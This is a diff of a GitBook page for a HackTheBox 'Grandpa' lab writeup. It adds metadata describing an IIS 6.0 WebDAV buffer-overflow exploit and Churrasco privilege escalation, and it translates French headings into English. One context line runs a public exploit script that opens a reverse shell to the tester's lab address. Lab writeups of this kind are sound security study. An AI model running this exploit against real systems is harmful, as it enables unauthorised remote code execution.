@@ -1,9 +1,27 @@
 ---
+description: >-
+  Grandpa HackTheBox Easy Windows machine writeup covering Microsoft IIS 6.0 - WebDAV 'ScStoragePathFromUrl' Remote Buffer Overflow [RCE] and Token Kidnapping - Churrasco [privilege escalation], with practical commands, foothold analysis, and privilege escalation notes.
 icon: windows
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
-
-# Grandpa HackTheBox (compte-rendu)
-
+# Grandpa HackTheBox Writeup
 {% embed url="https://app.hackthebox.com/machines/Grandpa" %}
 
 {% hint style="warning" %}
@@ -223,7 +241,7 @@ python2 iis6webdav.py 10.10.10.14 80 10.10.14.32 443
 
 <figure><img src="../../../.gitbook/assets/image (2813).png" alt=""><figcaption></figcaption></figure>
 
-## Élévation de privilèges
+## Privilege Escalation
 
 ### Explotation du Kernel - Windows Server 2003 <a href="#explotation-du-kernel-windows-server-2003" id="explotation-du-kernel-windows-server-2003"></a>
 
